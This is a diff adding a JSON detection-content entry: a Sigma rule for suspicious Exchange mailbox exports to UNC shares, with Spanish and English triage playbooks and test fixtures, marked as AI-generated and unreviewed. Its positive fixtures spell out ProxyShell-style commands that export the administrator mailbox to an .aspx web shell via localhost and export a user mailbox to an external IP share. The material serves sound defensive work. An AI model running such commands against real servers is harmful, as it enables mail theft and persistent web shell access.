@@ -1,0 +1,123 @@
+{
+  "rule": {
+    "id": "4a241dea-235b-4a7e-8d76-50d817b146c4",
+    "title": "Suspicious PowerShell Mailbox Export to Share - PS",
+    "level": "critical",
+    "status": "test",
+    "author": "Nasreddine Bencherchali (Nextron Systems)",
+    "path": "windows/powershell/powershell_script/posh_ps_mailboxexport_share.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/powershell/powershell_script/posh_ps_mailboxexport_share.yml",
+    "license": "DRL-1.1",
+    "techniques": [],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Script Block Logging de PowerShell registró New-MailboxExportRequest exportando un buzón a una ruta UNC sin comillas. Este patrón se usó en la explotación de ProxyShell para dejar un web shell en servidores Exchange.",
+      "what_it_detects": "Eventos 4104 cuyo ScriptBlockText contiene a la vez 'New-MailboxExportRequest', ' -Mailbox ' y ' -FilePath \\\\', es decir, la exportación de un buzón a un recurso compartido local o remoto.",
+      "why_it_matters": "Un atacante puede exportar buzones para robar correo (exfiltración) o escribir un .pst con código en una carpeta publicada por IIS. Ese archivo funciona como web shell y permite ejecución de código persistente en Exchange.",
+      "triage_steps": [
+        "Lea ScriptBlockText: anote el buzón, el host UNC (localhost, 127.0.0.1 o el propio servidor son señal de alerta) y la extensión del archivo (.aspx, .ashx son de alto riesgo).",
+        "Verifique si FilePath apunta a inetpub, aspnet_client, owa o ecp; de ser así, trátelo como probable despliegue de web shell.",
+        "Identifique Computer, el usuario y el proceso host de PowerShell (por ejemplo w3wp.exe o PowerShell remoto de Exchange) que ejecutó el bloque.",
+        "Revise los logs de IIS del host en +/- 15 minutos buscando solicitudes a autodiscover.json con '/powershell' y anote la IP de origen.",
+        "Ejecute Get-MailboxExportRequest y revise el log de auditoría de administración por asignaciones del rol 'Mailbox Import Export'.",
+        "Busque archivos nuevos en la ruta de exportación y procesos hijos de w3wp.exe en el mismo host.",
+        "Busque alertas previas del mismo servidor, usuario e IP de origen."
+      ],
+      "false_positives": [
+        "La regla no indica falsos positivos conocidos. Rara vez, un administrador de Exchange exporta un buzón a un recurso PST aprobado con ruta UNC sin comillas; confírmelo con un ticket de cambio."
+      ],
+      "response_steps": [
+        "Confirme con el equipo de Exchange si la exportación estaba autorizada; si no, escale como incidente.",
+        "Elimine las solicitudes de exportación y ponga en cuarentena el archivo generado, tras guardar una copia y su hash.",
+        "Aísle el servidor Exchange de Internet si se confirma actividad de web shell o ProxyShell.",
+        "Retire asignaciones no autorizadas del rol 'Mailbox Import Export' y restablezca las credenciales de las cuentas involucradas.",
+        "Aplique parches a Exchange, revise los directorios web en busca de otros web shells y preserve los logs."
+      ],
+      "severity_rationale": "El nivel crítico es adecuado porque este comando casi nunca se usa legítimamente y apunta a robo de correo o instalación de un web shell en Exchange."
+    },
+    "en": {
+      "summary": "PowerShell Script Block Logging recorded New-MailboxExportRequest exporting a mailbox to an unquoted UNC path. This pattern was used in ProxyShell exploitation to drop a web shell on an Exchange server.",
+      "what_it_detects": "Event 4104 script blocks whose ScriptBlockText contains all of 'New-MailboxExportRequest', ' -Mailbox ' and ' -FilePath \\\\', meaning a mailbox export to a remote or local network share.",
+      "why_it_matters": "Attackers can use mailbox exports to steal email (exfiltration) or write an attacker-controlled .pst file containing script code into a web-accessible folder. That file then works as a web shell and gives the attacker persistent code execution on Exchange.",
+      "triage_steps": [
+        "Read ScriptBlockText: note the target mailbox, the UNC host (localhost, 127.0.0.1 or the server's own name is a red flag) and the file extension (.aspx, .ashx are high risk).",
+        "Check if the FilePath points to inetpub, aspnet_client, owa or ecp directories; if so, treat it as likely web shell deployment.",
+        "Identify the Computer, the user and the PowerShell host process (for example w3wp.exe or Exchange remote PowerShell) that ran the script block.",
+        "Review IIS logs on the host within +/- 15 minutes for autodiscover.json requests with '/powershell' in the URL and note the source IP.",
+        "Run Get-MailboxExportRequest and check the Exchange admin audit log for related New-ManagementRoleAssignment ('Mailbox Import Export' role) actions.",
+        "Look for new files at the export path and for child processes of w3wp.exe on the same host.",
+        "Search for earlier alerts on the same server, user and source IP."
+      ],
+      "false_positives": [
+        "The rule lists none known. Rarely, an Exchange admin may export a mailbox to an approved PST file share with an unquoted UNC path; confirm with a change ticket and the share owner."
+      ],
+      "response_steps": [
+        "Confirm with the Exchange team whether the export was authorized; if not, escalate as an incident.",
+        "Remove pending or completed export requests and quarantine any file created at the target path after taking a copy and its hash.",
+        "Isolate the Exchange server from the internet if web shell or ProxyShell activity is confirmed.",
+        "Remove unauthorized 'Mailbox Import Export' role assignments and reset credentials of the accounts involved.",
+        "Patch Exchange, scan web directories for other web shells, and preserve logs for the investigation."
+      ],
+      "severity_rationale": "Critical fits because this exact command is rarely used legitimately and points to mailbox data theft or web shell planting on Exchange."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "ProxyShell-style export of the administrator mailbox to a .aspx file in aspnet_client via a localhost UNC path",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "EXCH-01.andes.example.com",
+          "ScriptBlockId": "3f2a9c1e-7b4d-4e2a-9f10-5c8d2e6b7a01",
+          "ScriptBlockText": "New-MailboxExportRequest -Mailbox administrator@example.com -FilePath \\\\127.0.0.1\\C$\\inetpub\\wwwroot\\aspnet_client\\a1b2.aspx",
+          "Path": ""
+        }
+      },
+      {
+        "description": "Mailbox export to a remote share on an external-looking host",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "EXCH-02.andes.example.com",
+          "ScriptBlockId": "9d0e4b7a-1c2f-4a3b-8e5d-6f7a8b9c0d12",
+          "ScriptBlockText": "New-MailboxExportRequest -Mailbox jperez -FilePath \\\\198.51.100.23\\drop\\jperez.pst",
+          "Path": ""
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate admin export to a local drive path, no UNC prefix",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "EXCH-01.andes.example.com",
+          "ScriptBlockId": "1a2b3c4d-5e6f-4a7b-8c9d-0e1f2a3b4c5d",
+          "ScriptBlockText": "New-MailboxExportRequest -Mailbox mlopez -FilePath D:\\Exports\\mlopez.pst",
+          "Path": ""
+        }
+      },
+      {
+        "description": "Admin only checking status of export requests",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "EXCH-01.andes.example.com",
+          "ScriptBlockId": "6b7c8d9e-0f1a-4b2c-9d3e-4f5a6b7c8d9e",
+          "ScriptBlockText": "Get-MailboxExportRequest -Status Completed | Remove-MailboxExportRequest -Confirm:$false",
+          "Path": ""
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
